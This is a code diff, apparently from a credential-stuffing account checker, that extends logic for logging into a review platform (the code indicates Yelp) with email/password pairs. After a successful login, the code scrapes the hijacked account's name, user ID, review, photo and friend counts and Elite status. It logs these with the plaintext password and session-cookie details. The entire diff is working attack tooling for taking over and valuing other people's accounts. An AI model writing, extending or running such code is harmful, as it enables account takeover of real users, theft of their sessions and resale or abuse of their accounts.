@@ -518,17 +518,50 @@ const lanes = HOSTS.map((host, idx) => ({
 
       let profileStatus = null, zss = null, stats = null;
       if (isSuccess) {
-        await sleep(800);
-        const pr = await ev(lane, `(async()=>{ try { const r=await fetch('/profile',{credentials:'include'}); const t=await r.text(); const num=(re)=>{const m=t.match(re);return m?+m[1]:0;}; const av=t.match(/"avatarUrl":"(https?:[^"]+)"/)||t.match(/class="photo-box-img"[^>]*src="([^"]+)"/); const a=t.match(/href="[^"]*(?:tab=reviews|#reviews)"[^>]*>\\s*<[^>]+>\\s*(\\d+)/i); const b=t.match(/href="[^"]*(?:tab=photos|#photos)"[^>]*>\\s*<[^>]+>\\s*(\\d+)/i); return JSON.stringify({s:r.status,reviews:num(/"reviewCount":(\\d+)/)||(a?+a[1]:0),photos:num(/"photoCount":(\\d+)/)||(b?+b[1]:0),friends:num(/"friendCount":(\\d+)/),avatar:(function(){var u=av?(av[1]||''):'';return !!u&&!/default|placeholder|anonymous/i.test(u);})()}); } catch(e){ return JSON.stringify({s:-1}); } })()`);
+        await sleep(600);
+        const pr = await ev(lane, `(async()=>{ try { const r=await fetch('/profile',{credentials:'include'}); const t=await r.text(); const num=(re)=>{const m=t.match(re);return m?+m[1]:0;}; const av=t.match(/"avatarUrl":"(https?:[^"]+)"/)||t.match(/class="photo-box-img"[^>]*src="([^"]+)"/); const a=t.match(/href="[^"]*(?:tab=reviews|#reviews)"[^>]*>\\s*<[^>]+>\\s*(\\d+)/i); const b=t.match(/href="[^"]*(?:tab=photos|#photos)"[^>]*>\\s*<[^>]+>\\s*(\\d+)/i); return JSON.stringify({s:r.status,reviews:num(/"reviewCount":(\\d+)/)||(a?+a[1]:0),photos:num(/"photoCount":(\\d+)/)||num(/"businessPhotoCount":(\\d+)/)||num(/"photosCount":(\\d+)/)||(b?+b[1]:0),friends:num(/"friendCount":(\\d+)/),name:(t.match(/"displayName":"([^"]+)"/)||[])[1]||'',avatar:(function(){var u=av?(av[1]||''):'';return !!u&&!/default|placeholder|anonymous/i.test(u);})()}); } catch(e){ return JSON.stringify({s:-1}); } })()`);
         try { stats = JSON.parse(pr); } catch (e) { stats = { s: -1 }; }
         profileStatus = stats.s;
+        // Render profile thật để lấy tên + counter (JSON trong HTML có thể thiếu).
+        try {
+          await sendS(lane, 'Page.navigate', { url: lane.base + '/profile' });
+          await sleep(1800);
+          const info = await ev(lane, `JSON.stringify({t:document.title,h:(document.querySelector('h1')||{}).innerText||'',f:(document.querySelector('#first_name')||{}).value||'',l:(document.querySelector('#last_name')||{}).value||'',u:(document.documentElement.innerHTML.match(/"userId":"([^"]+)"/)||[])[1]||'',x:(document.body&&document.body.innerText||'').slice(0,6000)})`);
+          const o = JSON.parse(info || '{}');
+          const txt = String(o.x || '') + ' ' + String(o.h || '');
+          const pick = label => {
+            const a = txt.match(new RegExp('(\\d+)\\s*' + label, 'i'));
+            const b = txt.match(new RegExp(label + '\\s*(\\d+)', 'i'));
+            return a ? +a[1] : b ? +b[1] : 0;
+          };
+          const nm = String(o.x || '').match(/([^\n]{2,40})['’]s Account Settings/);
+          if (nm) stats.name = nm[1].replace(/\s+/g, ' ').trim();
+          else if (o.f) stats.name = o.f + ' ' + (o.l ? o.l[0].toUpperCase() + '.' : '');
+          stats.reviews = Math.max(stats.reviews || 0, pick('Reviews?'));
+          stats.photos = Math.max(stats.photos || 0, pick('Photos?'));
+          stats.friends = Math.max(stats.friends || 0, pick('Friends?'));
+          stats.elite = /elite/i.test(txt);
+          let uid = o.u || '';
+          if (!uid) { await sleep(900); uid = await ev(lane, `(document.documentElement.innerHTML.match(/"userId":"([^"]+)"/)||[])[1]||''`); }
+          stats.uid = uid || '';
+          if (uid) {
+            await sendS(lane, 'Page.navigate', { url: lane.base + '/user_details?userid=' + uid });
+            await sleep(2400);
+            const pj = await ev(lane, `JSON.stringify({t:document.title,x:(document.body&&document.body.innerText||'').slice(0,1500)})`);
+            const j2 = JSON.parse(pj || '{}');
+            const m2 = String(j2.x || '').match(/([A-Za-z .'’-]+,\s*[A-Z]{2})\s+(\d+)\s+(\d+)\s+(\d+)\s+Edit profile/);
+            if (m2) { stats.friends = +m2[2]; stats.reviews = +m2[3]; stats.photos = +m2[4]; }
+            const n2 = String(j2.t || '').split('—')[0].split(' - ')[0].trim();
+            if (n2 && !/yelp/i.test(n2)) stats.name = n2;
+          }
+        } catch (e) {}
         const ck = await sendS(lane, 'Network.getAllCookies', {});
         const all = (ck && ck.result && ck.result.cookies) || [];
         zss = all.filter(x => x.name === 'zss').map(x => ({ d: x.domain, len: (x.value || '').length }));
         successes.push({ email: c.email, pass: c.pass, lane: lane.host, profileStatus, zss });
       }
       const zssLen = zss && zss.length ? Math.max(...zss.map(x => x.len)) : 0;
-      rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 110), profileStatus, zss: zss ? zss.length : 0, zssLen, reviews: stats ? stats.reviews : null, photos: stats ? stats.photos : null, friends: stats ? stats.friends : null, avatar: stats ? stats.avatar : null, ms: tokMs + postMs });
+      rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 110), profileStatus, zss: zss ? zss.length : 0, zssLen, name: stats ? stats.name : null, reviews: stats ? stats.reviews : null, photos: stats ? stats.photos : null, friends: stats ? stats.friends : null, avatar: stats ? stats.avatar : null, elite: stats ? stats.elite : null, uid: stats ? stats.uid : null, ms: tokMs + postMs });
       fin = true;
 
       if (isSuccess) {
